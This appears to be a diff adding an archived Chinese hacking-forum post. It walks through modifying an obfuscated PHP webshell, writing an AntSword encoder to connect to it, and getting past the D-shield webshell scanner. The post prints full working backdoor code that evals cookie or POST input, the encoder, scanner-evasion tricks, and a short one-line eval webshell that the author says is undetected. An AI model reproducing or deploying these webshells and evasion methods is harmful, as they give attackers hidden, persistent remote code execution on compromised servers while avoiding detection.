@@ -1,0 +1,376 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>猥琐马儿问题解决+蚁剑改造+马儿过狗+简约一句话复活</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>猥琐马儿问题解决+蚁剑改造+马儿过狗+简约一句话复活</h1>
+
+<div class="meta">
+
+作者：heihu577
+
+<br>
+
+发布时间：2020-10-14 22:51:33
+
+<br>
+
+浏览：20377
+
+&nbsp;&nbsp;
+
+评论：37
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">猥琐马儿问题解决+蚁剑改造+马儿过狗+简约一句话复活</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-10-14 22:51:33</span>
+<span class="meta_comments"><a href="articles-58306.html#comments">37</a></span>
+                        <span class="meta_author"><a href="members-profile-12029.html" title="heihu577" rel="author" class="article-meta-data"><i class="fa fa-user"></i>heihu577</a></span>
+                        <span class="meta_eyes">20377</span>
+                        <span class="meta_thumbs_up">19</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><strong><font size="4">0x00 前言</font></strong><br>
+<br>
+仔细看了地气哥的一篇木马分析文章（<a href="https://www.t00ls.com/thread-58259-1-1.html" target="_blank">https://www.t00ls.com/thread-58259-1-1.html</a>），从中学习到了很多东西，非常感谢地气给我带来的知识，不然可能并没有此文。<br>
+<br>
+<strong><font size="4">0x01 问题分析</font></strong><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/20101422422fdff109bbe51b78.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/20101422422fdff109bbe51b78.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+在地气文章末尾留下了送给大家的彩蛋（认真读文章的我肯定不会中标~）。<br>
+<br>
+下边就和大家分享一下彩蛋的蛋是怎么玩儿的。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/2010142242a762e62fc17bd043.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/2010142242a762e62fc17bd043.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+在地气哥Payload工具中，key的值被复制了多次，为的是当我们输入Payload语句被程序进行serialize之后，将每一位都进行ASCII码后的异或运算，来逆推出加密的Base64代码，我们可以从第25-28行的语句中看到逆推过程，是因为从substr中来逐步ASCII码。<br>
+我们看一下当substr函数返回空时，情况是怎么样的。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/20101422434eed3e046ecbc9a7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/20101422434eed3e046ecbc9a7.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+我们看到，当substr截取不到任何东西时，PHP返回“空”，但是在进行ord强制转换后，返回的是实打实的0，因为地气哥中的key是写死的，当我们生成的Payload比较多的时候，就会出现0去异或程序中生成的第一次加密Payload某一位的情况，这显然是不合理的。<br>
+<br>
+<strong><font size="4">0x02 问题解决</font></strong><br>
+<br>
+解决该问题最有效的方法应该就是让程序动态的去复制粘贴Key，这样可以达到长度无限的情况。<br>
+<br>
+这里笔者粘贴出已修改的脚本：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/20101422436e9e4b81fd8701af.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/20101422436e9e4b81fd8701af.png" class="size-full visible animated" width="480px"></a></div><div id="code3"><pre><code>&lt;?php<br>
+$str = array(<br>
+&nbsp; &nbsp; 'ak'&nbsp; &nbsp; =&gt;&nbsp;&nbsp;'aec7e489-2fbc-4b15-871f-1d686eeb80dc',<br>
+&nbsp; &nbsp; 'a'&nbsp; &nbsp;&nbsp;&nbsp;=&gt;&nbsp;&nbsp;'e',<br>
+&nbsp; &nbsp; 'd'&nbsp; &nbsp;&nbsp;&nbsp;=&gt;&nbsp;&nbsp;$_GET['payload']<br>
+);<br>
+<br>
+$seria = serialize($str);<br>
+<br>
+$cookiepre = '';<br>
+$pass = str_repeat('t', strlen($seria) - 1);<br>
+$text = '';<br>
+for($i = 0; $i &lt; strlen($seria); $i++){<br>
+&nbsp; &nbsp; $text .= chr(ord($seria[$i]) ^ ord($pass));<br>
+}<br>
+<br>
+echo $pass . '&lt;br&gt;';<br>
+<br>
+$key = $str['ak'];<br>
+$value = '';<br>
+for($i = 0; $i &lt; strlen($text); $i++){<br>
+&nbsp; &nbsp; if(!$key[$i]){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$key .= $str['ak'];<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; $value .= chr(ord($text[$i]) ^ ord($key[$i]));<br>
+}<br>
+echo base64_encode($value);</code></pre></div>测试效果：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/20101422442ab81d5443733729.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/20101422442ab81d5443733729.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+成功解决了Payload长度问题。<br>
+<br>
+<strong><font size="4">0x03 神兵利器，何不利用？</font></strong><br>
+<br>
+既然解决了Payload长度问题，那么如果我们可以将该马儿更加方便的使用，那该多好啊。<br>
+<br>
+笔者想到的是，如果可以使用蚁剑去连接，那岂不是舒服的很。毕竟该国外马儿加密的流量非常强悍的。<br>
+<br>
+当然我们要想要与蚁剑进行交互，我们首先要解决一个问题，该问题是马儿中的unserialize函数。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/2010142244fd8802197b3578dd.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/2010142244fd8802197b3578dd.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+Unserialize函数是用来反序列化的，但是他方便了PHP的同时却不太适合蚁剑，因为蚁剑是基于nodeJs而开发，同时遵循了Js的语法规则，我们知道在Js中定义数组必须为索引下标，在PHP中定义数组下标可以是字符串类型，这牵扯到了该马儿的核心：第48行的$vv[‘ak’]。如果我们使用unserialize函数，可能不太方便Js与PHP的交互。<br>
+在一个正常的WEB应用中，前台（Js）与后台（PHP/JAVA等）语言中，Json为主要的传输数据的格式，这里笔者将unserialize函数改为json_decode。如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/20101422450eb89915f72f2f5b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/20101422450eb89915f72f2f5b.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+这样起来我们就可以在nodeJs与PHP之间搭建一个沟通的桥梁。<br>
+新马儿代码：<div id="code0"><pre><code class="php">&lt;?php<br>
+$da59aa5 = 208;<br>
+$GLOBALS['w8fd00d8'] = Array();<br>
+global $w8fd00d8;<br>
+$w8fd00d8 = $GLOBALS;<br>
+${"\x47\x4c\x4fB\x41\x4c\x53"}['a904'] = "\x2f\x25\x32\x54\x75\x3a\x5e\x36\x31\x48\x21\x5b\x30\x66\x20\x5f\x56\x5a\x4d\x23\x3e\x37\x71\x29\x26\x2c\x68\x7e\x5c\x9\x64\x69\x6e\x3c\x6b\x2b\x61\x2d\x4a\x47\x42\x7c\xa\x6a\x7b\x6f\x52\x27\x4c\x39\x55\x63\x4b\x7a\x49\x3f\x5d\x76\x33\x59\x43\x62\x24\x38\x79\x70\x72\x67\x28\x35\x46\x3d\x7d\x65\x57\x41\x53\x44\x73\x60\x58\x34\x77\x22\x6c\x6d\x4e\x45\x4f\x40\x78\x74\x50\xd\x2a\x2e\x3b\x51";<br>
+@ini_set('error_log', NULL);<br>
+@ini_set('log_errors', 0);<br>
+@ini_set('max_execution_time', 0);<br>
+@set_time_limit(0);<br>
+if (!defined('ALREADY_RUN_366afb8a8a2355ab21fbf11ba1a02fba')){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;define('ALREADY_RUN_366afb8a8a2355ab21fbf11ba1a02fba', 1);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$vv = NULL;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$kk = NULL;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$w8fd00d8['c77700426'] = 'aec7e489-2fbc-4b15-871f-1d686eeb80dc';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;global $c77700426;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;function&nbsp;&nbsp;e664fd($vv, $kk){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;global $w8fd00d8;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$n513761 = "";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for ($i=0;$i&lt;strlen($vv);){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; for ($p=0;$p&lt;strlen($kk) &amp;&amp; $i&lt;strlen($vv);$p++, $i++){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$n513761 .= chr(ord($vv[$i]) ^ ord($kk[$p]));<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return $n513761;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;function&nbsp;&nbsp;x184f5cc($vv, $kk){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; global $w8fd00d8;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; global $c77700426;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; return e664fd(e664fd($vv, $c77700426), $kk);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;foreach ($_COOKIE as $k=&gt;$v){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$vv = $v;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$kk = $k;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (!$vv){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; foreach ($_POST as $k=&gt;$v){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $vv = $v;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $kk = $k;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$vv = @json_decode(x184f5cc(base64_decode($vv), $kk), true);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (isset($vv['a'.'k']) &amp;&amp; $c77700426==$vv['a'.'k']){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if ($vv['a'] == 'i'){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$l71c40 = Array('p'.'v' =&gt; @phpversion(),'s'.'v' =&gt; '1'.'.'.'0'.'-'.'1',);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;echo @serialize($l71c40);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; elseif ($vv['a'] == 'e'){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; eval/*r49557ec*/($vv['d']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; exit();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+<br>
+?&gt;</code></pre></div><strong><font size="4">0x04 蚁剑改造及使用演示</font></strong><br>
+<br>
+下边笔者就编写了一个蚁剑的编码器，他用于链接该木马。<br>
+<br>
+编码器代码:<div id="code1"><pre><code class="php">/**<br>
+ * php::base64编码器<br>
+ * Create at: 2020/10/14 13:38:35<br>
+ */<br>
+<br>
+'use strict';<br>
+/*<br>
+* @param&nbsp;&nbsp;{String} pwd&nbsp; &nbsp;连接密码<br>
+* @param&nbsp;&nbsp;{Array}&nbsp;&nbsp;data&nbsp;&nbsp;编码器处理前的 payload 数组<br>
+* @return {Array}&nbsp;&nbsp;data&nbsp;&nbsp;编码器处理后的 payload 数组<br>
+*/<br>
+module.exports = (pwd, data, ext={}) =&gt; {<br>
+&nbsp;&nbsp;// ##########&nbsp; &nbsp; 请在下方编写你自己的代码&nbsp; &nbsp;###################<br>
+&nbsp;&nbsp;// 以下代码为 PHP Base64 样例<br>
+&nbsp;&nbsp;let obj = {'ak':'aec7e489-2fbc-4b15-871f-1d686eeb80dc','a':'e','d':data['_']};<br>
+&nbsp;&nbsp;let objStr = JSON.stringify(obj);<br>
+&nbsp;&nbsp;// 生成一个随机变量名<br>
+&nbsp;&nbsp;let pass = 't';<br>
+&nbsp;&nbsp;let t = pass.repeat(obj.d.length - 1);<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;let text = '';<br>
+&nbsp;&nbsp;for(let i = 0; i &lt; objStr.length; i ++){<br>
+&nbsp; &nbsp; text += String.fromCharCode(objStr[i].charCodeAt() ^ t.charCodeAt());<br>
+&nbsp;&nbsp;}<br>
+&nbsp;&nbsp;let key = obj.ak;<br>
+&nbsp;&nbsp;var value = '';<br>
+&nbsp;&nbsp;for(let i = 0; i &lt; text.length; i++){<br>
+&nbsp; &nbsp; if(!key[i]){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;key += obj.ak;<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; value += String.fromCharCode(text[i].charCodeAt() ^ key[i].charCodeAt());<br>
+&nbsp;&nbsp;}<br>
+&nbsp;&nbsp;data[t] = Buffer.from(value).toString('base64');<br>
+&nbsp;&nbsp;<br>
+<br>
+&nbsp;&nbsp;// ##########&nbsp; &nbsp; 请在上方编写你自己的代码&nbsp; &nbsp;###################<br>
+<br>
+&nbsp;&nbsp;// 删除 _ 原有的payload<br>
+&nbsp;&nbsp;delete data['_'];<br>
+&nbsp;&nbsp;// 返回编码器处理后的 payload 数组<br>
+&nbsp;&nbsp;return data;<br>
+}</code></pre></div>当然，该编码器的第15行的ak值，需要与马儿中的key所对应。<br>
+<br>
+演示：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/2010142246ee4f5d78dd8abc55.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/2010142246ee4f5d78dd8abc55.gif" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+（马儿密码任意即可）<br>
+<br>
+<strong><font size="4">0x05 狗儿的友情提示</font></strong><br>
+<br>
+该马儿流量是很强悍了，但是脚本本身并不免杀。<br>
+<br>
+我们看一下马儿被D盾吊锤：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/201014224680d6e2ad321ae08b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/201014224680d6e2ad321ae08b.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+怎么办呢？绕啊，这么好的马子，编码器都完成了，不能前功尽弃！<br>
+<br>
+看到提示eval后门，参数$vv那边有问题，我们看一下：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/201014224756cf362a7b38e28b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/201014224756cf362a7b38e28b.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+很简单，使用笔者之前17年提到的NULL拼接大法（虽然一些普遍的马儿都已经过不了了）。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/2010142247f46ccecb208e0c2f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/2010142247f46ccecb208e0c2f.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+现在不报eval的错误了，有戏！<br>
+<br>
+可以看到爆出$GLOBALS的错误，我们直接转移到第6行看一下。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/2010142248cb1dc77429ac1e25.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/2010142248cb1dc77429ac1e25.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+该代码对整个马儿不太影响，直接删掉！<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/20101422488aaf0ee278855626.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/20101422488aaf0ee278855626.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+我们在看一下结果：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/2010142248cac43538827cbea3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/2010142248cac43538827cbea3.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+ByPass！<br>
+<br>
+<strong><font size="4">0x06 通过该马解锁的绕过方式</font></strong><br>
+<br>
+通过地气哥的一些分析，从其中得到一些灵感，NULL拼接不再孤独，再次奔放~！<br>
+之前一直疏忽一个问题，$GLOBALS到底里面存放一些什么东西，今天，我们var_dump一下看看。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/2010142249f1ccd1bbb11b700c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/2010142249f1ccd1bbb11b700c.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+可以看到$_GET/$_POST/$_COOKIE都存放在这些东西里面。<br>
+这个时候笔者想到了eval/**/()格式，以及一些变量值的混淆，写出第二个简约一句话木马。<div id="code2"><pre><code class="php">&lt;?php<br>
+$a = $GLOBALS;<br>
+$str = '_GET';<br>
+eval(''. $a[$str]['c']. NULL);</code></pre></div>Phpinfo:<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/2010142249841da2a4527be2cf.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/2010142249841da2a4527be2cf.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+D盾测试:<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/201014224933ef5ef34eef3850.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/201014224933ef5ef34eef3850.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+2020年10月14日22点38分正常过D盾！<br>
+<br>
+TCV: 么么哒</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/20/29_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12029.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">heihu577</span></a><span class="posts">67篇文章</span><span class="posts">689篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
